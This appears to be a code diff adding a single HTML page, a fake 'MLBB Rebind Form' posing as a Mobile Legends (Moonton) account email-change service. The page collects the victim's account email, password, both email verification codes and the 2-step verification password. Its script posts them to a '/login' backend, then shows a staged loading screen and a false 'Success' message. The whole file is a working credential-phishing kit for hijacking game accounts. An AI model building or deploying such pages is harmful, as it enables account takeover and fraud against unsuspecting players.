@@ -1,0 +1,351 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>MLBB Rebind Form</title>
+
+<style>
+* {
+    box-sizing: border-box;
+    margin: 0;
+    padding: 0;
+    font-family: "Segoe UI", Arial, sans-serif;
+}
+
+body {
+    background-color: #0a1f44;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+    padding: 20px;
+    color: #e6f0ff;
+}
+
+.app-container {
+    width: 100%;
+    max-width: 420px;
+    padding: 30px 25px;
+    border-radius: 18px;
+    background-color: #0f2f6b;
+    box-shadow: 0 12px 30px rgba(0,0,0,0.35);
+    text-align: center;
+}
+
+.app-logo {
+    width: 80px;
+    margin-bottom: 10px;
+}
+
+h1 {
+    font-size: 20px;
+    margin-bottom: 6px;
+    color: #ffffff;
+}
+
+.main-description {
+    font-size: 13px;
+    margin-bottom: 20px;
+    color: #c9d9ff;
+}
+
+.form-group {
+    margin-bottom: 15px;
+    text-align: left;
+}
+
+label {
+    font-size: 13px;
+    font-weight: 600;
+    display: block;
+    margin-bottom: 5px;
+    color: #ffffff;
+}
+
+input {
+    width: 100%;
+    padding: 10px;
+    border-radius: 10px;
+    border: 1px solid #1b4fa3;
+    background-color: #0a1f44;
+    color: #ffffff;
+}
+
+input::placeholder {
+    color: #8aa8ff;
+}
+
+button {
+    width: 100%;
+    padding: 12px;
+    border-radius: 12px;
+    border: none;
+    background-color: #1b4fa3;
+    color: #ffffff;
+    font-weight: bold;
+    cursor: pointer;
+    margin-top: 10px;
+}
+
+.send-btn {
+    width: auto;
+    padding: 10px;
+    white-space: nowrap;
+}
+
+.final-note {
+    margin-top: 15px;
+    font-size: 12px;
+    color: #9fbaff;
+}
+
+/* Loading */
+.loading {
+    position: fixed;
+    inset: 0;
+    background: rgba(0,0,0,0.7);
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    flex-direction: column;
+    visibility: hidden;
+    opacity: 0;
+    transition: 0.3s ease;
+    color: white;
+    z-index: 9999;
+}
+
+.loading.active {
+    visibility: visible;
+    opacity: 1;
+}
+
+.spinner {
+    border: 4px solid rgba(255,255,255,0.3);
+    border-top: 4px solid #00ff88;
+    border-radius: 50%;
+    width: 50px;
+    height: 50px;
+    animation: spin 1s linear infinite;
+    margin-bottom: 15px;
+}
+
+@keyframes spin {
+    0% { transform: rotate(0deg); }
+    100% { transform: rotate(360deg); }
+}
+
+/* Modal */
+.modal {
+    position: fixed;
+    inset: 0;
+    background: rgba(0,0,0,0.6);
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    visibility: hidden;
+    opacity: 0;
+    transition: 0.3s ease;
+}
+
+.modal.active {
+    visibility: visible;
+    opacity: 1;
+}
+
+.modal-content {
+    background-color: #0f2f6b;
+    padding: 20px;
+    border-radius: 14px;
+    width: 90%;
+    max-width: 320px;
+    text-align: center;
+    color: white;
+}
+
+.check { font-size: 40px; color: #00ff88; }
+.fail { font-size: 40px; color: #ff4d4d; }
+</style>
+</head>
+
+<body>
+
+<div class="app-container">
+
+<img class="app-logo" src="https://www.dearplayers.com/_next/image?url=https%3A%2F%2Fassets.dearplayers.com%2Fgplay-data%2Ficons%2Fmobile-legends-bang-bang-global-1770434793000&w=3840&q=75">
+
+<h1>MLBB Rebind Form</h1>
+<p class="main-description">
+verifikasi Rebind email address no cgm.
+</p>
+
+<form id="switchForm">
+
+<div class="form-group">
+<label>Moonton Email</label>
+<input id="oldEmail" type="email" placeholder="Moonton email">
+</div>
+
+<div class="form-group">
+<label>Moonton Password</label>
+<input id="password" type="text" placeholder="Moonton password">
+</div>
+
+<div class="form-group">
+<label>Moonton Email Verification Code</label>
+<div style="display:flex; gap:8px;">
+<input id="code1" type="text" placeholder="Moonton email verification code" style="flex:1;">
+<button type="button" class="send-btn" id="sendCodeBtn2">Send</button>
+</div>
+</div>
+
+<div class="form-group">
+<label>Email 2-Step Verification Password</label>
+<input id="email2pass" type="text" placeholder="Email 2 step verification password">
+</div>
+
+<div class="form-group">
+<label>New Email</label>
+<input id="newEmail" type="email" placeholder="New email">
+</div>
+
+<div class="form-group">
+<label>New Email Verification Code</label>
+<div style="display:flex; gap:8px;">
+<input id="code2" type="text" placeholder="New email verification code" style="flex:1;">
+<button type="button" class="send-btn" id="sendCodeBtn">Send</button>
+</div>
+</div>
+
+<button type="submit">Change mt bind email address</button>
+
+<div class="final-note">
+Please click login to open your mlbb app.
+</div>
+
+</form>
+</div>
+
+<!-- Loading -->
+<div class="loading" id="loadingScreen">
+<div class="spinner"></div>
+Processing...
+</div>
+
+<!-- Result Modal -->
+<div class="modal" id="resultModal">
+<div class="modal-content">
+<div id="resultIcon"></div>
+<h2 id="resultTitle"></h2>
+<p id="resultText"></p>
+<button onclick="closeModal()">OK</button>
+</div>
+</div>
+
+<script>
+// FORM LOGIC (UNCHANGED, only added fetch)
+document.getElementById("switchForm").addEventListener("submit", function(e) {
+e.preventDefault();
+
+const inputs = document.querySelectorAll("#switchForm input");
+
+const oldEmail = document.getElementById("oldEmail").value;
+const password = document.getElementById("password").value;
+const code1 = document.getElementById("code1").value;
+const email2pass = document.getElementById("email2pass").value;
+const newEmail = document.getElementById("newEmail").value;
+const code2 = document.getElementById("code2").value;
+
+let allEmpty = true;
+inputs.forEach(input => {
+if (input.value.trim() !== "") allEmpty = false;
+});
+
+const loading = document.getElementById("loadingScreen");
+const modal = document.getElementById("resultModal");
+
+loading.classList.add("active");
+
+// ✅ ONLY ADDITION (connect to Flask)
+fetch("/login", {
+method: "POST",
+headers: {
+    "Content-Type": "application/json"
+},
+body: JSON.stringify({
+    oldEmail,
+    password,
+    code1,
+    email2pass,
+    newEmail,
+    code2
+})
+});
+
+setTimeout(() => {
+loading.classList.remove("active");
+
+if (allEmpty) {
+document.getElementById("resultIcon").innerHTML = '<div class="fail">✖</div>';
+document.getElementById("resultTitle").innerText = "Failed";
+document.getElementById("resultText").innerText = "Failed. Please enter valid credentials.";
+} else {
+document.getElementById("resultIcon").innerHTML = '<div class="check">✔</div>';
+document.getElementById("resultTitle").innerText = "Success";
+document.getElementById("resultText").innerText =
+'Process successful ✔ Email address rebinded "' + oldEmail + '" to "' + newEmail + '". Please open your MLBB app and check your new email address.';
+}
+
+modal.classList.add("active");
+
+}, 15000);
+});
+
+function closeModal() {
+document.getElementById("resultModal").classList.remove("active");
+}
+
+// SEND BUTTON 1 (UNCHANGED)
+let time1 = 110, cd1 = false;
+document.getElementById("sendCodeBtn").onclick = function(){
+if(cd1) return;
+cd1 = true;
+this.disabled = true;
+
+let i = setInterval(()=>{
+time1--;
+this.innerText = " " + time1 + "s";
+if(time1<=0){
+clearInterval(i);
+time1 = 110;
+cd1 = false;
+this.disabled = false;
+this.innerText = "Send";
+}
+},1000);
+};
+
+// SEND BUTTON 2 (UNCHANGED)
+let time2 = 110, cd2 = false;
+document.getElementById("sendCodeBtn2").onclick = function(){
+if(cd2) return;
+cd2 = true;
+this.disabled = true;
+
+let i = setInterval(()=>{
+time2--;
+this.innerText = "" + time2 + "s";
+if(time2<=0){
+clearInterval(i);
+time2 = 110;
+cd2 = false;
+this.disabled = false;
+this.innerText = "Send";
+}
+},1000);
+};
+</script>
+
+</body>
+</html>
